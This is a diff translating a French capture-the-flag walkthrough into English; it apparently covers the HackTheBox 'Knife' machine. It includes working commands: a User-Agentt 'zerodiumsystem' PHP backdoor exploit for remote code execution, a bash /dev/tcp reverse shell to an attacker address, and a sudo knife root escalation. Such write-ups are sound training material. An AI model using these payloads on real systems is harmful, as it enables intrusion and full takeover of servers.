@@ -33,21 +33,21 @@ Skills:
 
 ## Reconnaissance
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/{EE253AC9-7772-41F8-9BF0-FEEA0B28310E}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (965).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn --min-rate 5000 10.10.10.242 -oG allPorts
@@ -55,15 +55,15 @@ nmap -p- --open -sS -n -Pn --min-rate 5000 10.10.10.242 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/{6265CB65-8828-40B2-8808-99EB369C51DA}.png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Scanning open ports with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (22,80)
+Using the extractPorts function to synthetically display open ports and copy them to the clipboard (22.80)
 
 <figure><img src="../../../.gitbook/assets/{6B2860F0-3B0F-47EE-BA9E-A790D67446EE}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap:**
+**Port version scan with Nmap:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV 10.10.10.242 -oN targeted
@@ -75,7 +75,7 @@ nmap -sCV 10.10.10.242 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (966).png" alt=""><figcaption></figcaption></figure>
 
-Avec l'outil **WhatWeb**, on identifie une version vulnérable de PHP :
+With the **WhatWeb** tool, we identify a vulnerable version of PHP:
 
 ```bash
 whatweb http://10.10.10.242
@@ -90,27 +90,27 @@ on trouve une vulnerabilite associe au user-agent de php de cette version
 
 {% embed url="https://www.exploit-db.com/exploits/49933" %}
 
-Une vulnérabilité dans `User-Agent` permet d'exécuter du code à distance.
+A vulnerability in `User-Agent` allows remote code execution.
 
-1. **Exécution de commande simple**\
-   Envoyez une requête HTTP avec un `User-Agent` modifié :
+1. **Simple command execution**\
+Send an HTTP request with a modified `User-Agent`:
 
 ```bash
 curl -s -X GET http://10.10.10.242 -H "User-Agentt: zerodiumsystem('id');"
 ```
 
-Résultat : Le groupe utilisateur `james` apparaît dans la réponse.
+Result: The user group `james` appears in the response.
 
 <figure><img src="../../../.gitbook/assets/image (969).png" alt=""><figcaption></figcaption></figure>
 
 2. **Obtention d'un reverse shell**\
-   Configurer un listener sur votre machine :
+Configure a listener on your machine:
 
 ```bash
 nc -nvlp 443
 ```
 
-Puis envoyer la commande pour exécuter un reverse shell :
+Then send the command to execute a reverse shell:
 
 ```bash
 curl -s -X GET http://10.10.10.242 -H "User-Agentt: zerodiumsystem('bash -c \"bash -i >& /dev/tcp/10.10.14.26/443 0>&1\"');"
@@ -118,7 +118,7 @@ curl -s -X GET http://10.10.10.242 -H "User-Agentt: zerodiumsystem('bash -c \"ba
 
 <figure><img src="../../../.gitbook/assets/image (970).png" alt=""><figcaption></figcaption></figure>
 
-3. **Amélioration de l'expérience dans le shell**\
+3. **Improved shell experience**\
    Rendre le terminal plus interactif :
 
 ```bash
@@ -138,13 +138,13 @@ stty rows 44 columns 184
 
 ## Privilege Escalation
 
-**Analyse des permissions Sudo**
+**Analysis of Sudo permissions**
 
-En exécutant `sudo -l`, on observe que l'utilisateur peut exécuter le binaire `knife` en tant que root :
+By running `sudo -l`, we observe that the user can run the `knife` binary as root:
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/{0CD289DE-20E3-4A68-90F7-809556CDC11A}.png" alt=""><figcaption></figcaption></figure></div>
 
-Ce binaire est référencé sur GTFOBins comme permettant une élévation de privilèges.
+This binary is referenced on GTFOBins as allowing privilege escalation.
 
 {% embed url="https://gtfobins.github.io/gtfobins/knife/#sudo" %}
 
@@ -152,7 +152,7 @@ Ce binaire est référencé sur GTFOBins comme permettant une élévation de pri
 
 **Exploitation**
 
-Utilisez la commande ci-dessus pour obtenir un shell root.
+Use the above command to get a root shell.
 
 ```bash
 sudo /usr/bin/knife exec -E 'exec "/bin/sh"'
